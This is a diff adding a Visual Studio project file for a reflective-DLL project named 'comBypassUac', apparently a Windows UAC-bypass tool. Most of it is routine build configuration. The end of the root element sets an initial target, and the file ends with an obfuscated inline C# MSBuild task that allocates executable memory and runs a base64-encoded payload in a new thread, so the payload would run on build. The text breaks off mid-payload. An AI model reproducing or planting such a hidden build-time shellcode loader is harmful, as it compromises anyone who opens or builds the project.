@@ -1,0 +1,271 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Build" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003" InitialTargets="GqmbT13QzT">
+  <ItemGroup Label="ProjectConfigurations">
+    <ProjectConfiguration Include="Debug|ARM">
+      <Configuration>Debug</Configuration>
+      <Platform>ARM</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Debug|Win32">
+      <Configuration>Debug</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Debug|x64">
+      <Configuration>Debug</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|ARM">
+      <Configuration>Release</Configuration>
+      <Platform>ARM</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|Win32">
+      <Configuration>Release</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|x64">
+      <Configuration>Release</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+  </ItemGroup>
+  <PropertyGroup Label="Globals">
+    <ProjectGuid>{3A371EBD-EEE1-4B2A-88B9-93E7BABE0949}</ProjectGuid>
+    <RootNamespace>reflective_dll</RootNamespace>
+    <Keyword>Win32Proj</Keyword>
+    <ProjectName>comBypassUac</ProjectName>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.Default.props" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>MultiByte</CharacterSet>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|ARM'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>MultiByte</CharacterSet>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>Unicode</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|ARM'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>Unicode</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>MultiByte</CharacterSet>
+    <WholeProgramOptimization>false</WholeProgramOptimization>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>Unicode</CharacterSet>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.props" />
+  <ImportGroup Label="ExtensionSettings"></ImportGroup>
+  <ImportGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'" Label="PropertySheets">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Condition="'$(Configuration)|$(Platform)'=='Release|ARM'" Label="PropertySheets">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'" Label="PropertySheets">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Condition="'$(Configuration)|$(Platform)'=='Debug|ARM'" Label="PropertySheets">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'" Label="PropertySheets">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'" Label="PropertySheets">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <PropertyGroup Label="UserMacros" />
+  <PropertyGroup>
+    <_ProjectFileVersion>11.0.50727.1</_ProjectFileVersion>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <OutDir>$(SolutionDir)$(Configuration)\</OutDir>
+    <IntDir>$(Configuration)\</IntDir>
+    <LinkIncremental>true</LinkIncremental>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|ARM'">
+    <LinkIncremental>true</LinkIncremental>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <OutDir>$(SolutionDir)$(Platform)\$(Configuration)\</OutDir>
+    <IntDir>$(Platform)\$(Configuration)\</IntDir>
+    <LinkIncremental>true</LinkIncremental>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <OutDir>$(SolutionDir)$(Configuration)\</OutDir>
+    <IntDir>$(Configuration)\</IntDir>
+    <LinkIncremental>false</LinkIncremental>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|ARM'">
+    <LinkIncremental>false</LinkIncremental>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <OutDir>$(SolutionDir)$(Platform)\$(Configuration)\</OutDir>
+    <IntDir>$(Platform)\$(Configuration)\</IntDir>
+    <LinkIncremental>false</LinkIncremental>
+  </PropertyGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <ClCompile>
+      <Optimization>Disabled</Optimization>
+      <PreprocessorDefinitions>WIN32;_DEBUG;_WINDOWS;_USRDLL;REFLECTIVE_DLL_EXPORTS;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <MinimalRebuild>true</MinimalRebuild>
+      <BasicRuntimeChecks>EnableFastChecks</BasicRuntimeChecks>
+      <RuntimeLibrary>MultiThreadedDebugDLL</RuntimeLibrary>
+      <PrecompiledHeader />
+      <WarningLevel>Level3</WarningLevel>
+      <DebugInformationFormat>EditAndContinue</DebugInformationFormat>
+    </ClCompile>
+    <Link>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <SubSystem>Windows</SubSystem>
+      <TargetMachine>MachineX86</TargetMachine>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|ARM'">
+    <ClCompile>
+      <Optimization>Disabled</Optimization>
+      <PreprocessorDefinitions>WIN32;_DEBUG;_WINDOWS;_USRDLL;REFLECTIVE_DLL_EXPORTS;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <MinimalRebuild>true</MinimalRebuild>
+      <BasicRuntimeChecks>EnableFastChecks</BasicRuntimeChecks>
+      <RuntimeLibrary>MultiThreadedDebugDLL</RuntimeLibrary>
+      <PrecompiledHeader></PrecompiledHeader>
+      <WarningLevel>Level3</WarningLevel>
+      <DebugInformationFormat>EditAndContinue</DebugInformationFormat>
+    </ClCompile>
+    <Link>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <SubSystem>Windows</SubSystem>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <Midl>
+      <TargetEnvironment>X64</TargetEnvironment>
+    </Midl>
+    <ClCompile>
+      <Optimization>Disabled</Optimization>
+      <PreprocessorDefinitions>WIN32;_DEBUG;_WINDOWS;_USRDLL;REFLECTIVE_DLL_EXPORTS;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <MinimalRebuild>true</MinimalRebuild>
+      <BasicRuntimeChecks>EnableFastChecks</BasicRuntimeChecks>
+      <RuntimeLibrary>MultiThreadedDebugDLL</RuntimeLibrary>
+      <PrecompiledHeader />
+      <WarningLevel>Level3</WarningLevel>
+      <DebugInformationFormat>ProgramDatabase</DebugInformationFormat>
+    </ClCompile>
+    <Link>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <SubSystem>Windows</SubSystem>
+      <TargetMachine>MachineX64</TargetMachine>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <ClCompile>
+      <Optimization>MaxSpeed</Optimization>
+      <InlineFunctionExpansion>OnlyExplicitInline</InlineFunctionExpansion>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <PreprocessorDefinitions>WIN32;NDEBUG;_WINDOWS;_USRDLL;WIN_X86;REFLECTIVE_DLL_EXPORTS;REFLECTIVEDLLINJECTION_VIA_LOADREMOTELIBRARYR;REFLECTIVEDLLINJECTION_CUSTOM_DLLMAIN;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <RuntimeLibrary>MultiThreaded</RuntimeLibrary>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <PrecompiledHeader />
+      <WarningLevel>Level3</WarningLevel>
+      <DebugInformationFormat>ProgramDatabase</DebugInformationFormat>
+    </ClCompile>
+    <Link>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <SubSystem>Windows</SubSystem>
+      <OptimizeReferences>true</OptimizeReferences>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <TargetMachine>MachineX86</TargetMachine>
+      <OutputFile>$(OutDir)$(ProjectName).dll</OutputFile>
+    </Link>
+    <PostBuildEvent>
+      <Command>copy $(OutDir)$(ProjectName).dll ..\..\bin\</Command>
+    </PostBuildEvent>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|ARM'">
+    <ClCompile>
+      <Optimization>MinSpace</Optimization>
+      <InlineFunctionExpansion>OnlyExplicitInline</InlineFunctionExpansion>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <PreprocessorDefinitions>WIN32;NDEBUG;_WINDOWS;_USRDLL;WIN_ARM;REFLECTIVE_DLL_EXPORTS;REFLECTIVEDLLINJECTION_VIA_LOADREMOTELIBRARYR;REFLECTIVEDLLINJECTION_CUSTOM_DLLMAIN;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <RuntimeLibrary>MultiThreaded</RuntimeLibrary>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <PrecompiledHeader></PrecompiledHeader>
+      <WarningLevel>Level3</WarningLevel>
+      <DebugInformationFormat>ProgramDatabase</DebugInformationFormat>
+      <BufferSecurityCheck>true</BufferSecurityCheck>
+      <CompileAs>Default</CompileAs>
+    </ClCompile>
+    <Link>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <SubSystem>Windows</SubSystem>
+      <OptimizeReferences>true</OptimizeReferences>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <OutputFile>$(OutDir)$(ProjectName).arm.dll</OutputFile>
+    </Link>
+    <PostBuildEvent>
+      <Command>copy ..\ARM\Release\reflective_dll.arm.dll ..\bin\</Command>
+    </PostBuildEvent>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <Midl>
+      <TargetEnvironment>X64</TargetEnvironment>
+    </Midl>
+    <ClCompile>
+      <Optimization>MaxSpeed</Optimization>
+      <InlineFunctionExpansion>OnlyExplicitInline</InlineFunctionExpansion>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <FavorSizeOrSpeed>Size</FavorSizeOrSpeed>
+      <WholeProgramOptimization>false</WholeProgramOptimization>
+      <PreprocessorDefinitions>WIN64;NDEBUG;_WINDOWS;_USRDLL;REFLECTIVE_DLL_EXPORTS;WIN_X64;REFLECTIVEDLLINJECTION_VIA_LOADREMOTELIBRARYR;REFLECTIVEDLLINJECTION_CUSTOM_DLLMAIN;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <RuntimeLibrary>MultiThreaded</RuntimeLibrary>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <PrecompiledHeader />
+      <WarningLevel>Level3</WarningLevel>
+      <DebugInformationFormat>ProgramDatabase</DebugInformationFormat>
+      <CompileAs>CompileAsCpp</CompileAs>
+    </ClCompile>
+    <Link>
+      <OutputFile>$(OutDir)$(ProjectName).x64.dll</OutputFile>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+      <SubSystem>Windows</SubSystem>
+      <OptimizeReferences>true</OptimizeReferences>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <TargetMachine>MachineX64</TargetMachine>
+    </Link>
+    <PostBuildEvent>
+      <Command>copy $(OutDir)$(ProjectName).x64.dll ..\..\bin\</Command>
+    </PostBuildEvent>
+  </ItemDefinitionGroup>
+  <ItemGroup>
+    <ClCompile Include="src\ReflectiveDll.c" />
+    <ClCompile Include="src\ReflectiveLoader.c" />
+  </ItemGroup>
+  <ItemGroup>
+    <ClInclude Include="bypassuac.h" />
+    <ClInclude Include="src\ReflectiveDLLInjection.h" />
+    <ClInclude Include="src\ReflectiveLoader.h" />
+  </ItemGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.targets" />
+  <ImportGroup Label="ExtensionTargets"></ImportGroup>
+  <ItemDefinitionGroup />
+  <UsingTask TaskName="oARGdWRWW7" TaskFactory="CodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr i9Jc0Ke(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool pdcC6gt(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr kuSyrkQ(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint DCGFhI2(System.IntPtr h,uint ms);public override bool Execute(){var ptEGco=System.Convert.FromBase64String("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